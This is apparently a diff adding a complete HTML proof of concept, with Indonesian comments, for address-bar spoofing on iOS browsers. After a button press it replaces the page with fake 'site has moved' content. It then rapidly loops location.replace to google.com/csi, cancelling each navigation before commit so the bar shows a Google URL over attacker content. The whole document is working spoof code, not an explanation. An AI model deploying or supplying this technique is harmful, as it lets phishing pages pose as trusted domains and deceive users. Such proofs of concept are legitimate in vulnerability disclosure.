@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>iOS No-Popup Spoof PoC</title>
+</head>
+<body>
+<button onclick="start()" style="font-size:18px;padding:12px">Mulai Spoof</button>
+<div id="log" style="font-family:monospace;font-size:11px;color:#888"></div>
+<script>
+function start() {
+    // 1. Konten palsu di jendela UTAMA
+    document.body.innerHTML = "<h1>This website has moved to http://fake.com</h1>" +
+        '<div id="log" style="font-family:monospace;font-size:11px;color:#888"></div>';
+    // 2. Loop navigasi: mulai navigasi baru ke /csi setiap 45ms,
+    //    membatalkan navigasi sebelumnya SEBELUM commit (csi 204 cepat).
+    //    Selama tidak ada yang commit: konten palsu tetap tampil,
+    //    bar menampilkan URL provisional google.com/csi.
+    //    replace() dipakai agar tombol back tidak dipenuhi entri.
+    var n = 0;
+    (function loop() {
+        if (n++ > 200) return;
+        location.replace("https://www.google.com/csi");
+        setTimeout(loop, 45);
+    })();
+}
+</script>
+</body>
+</html>
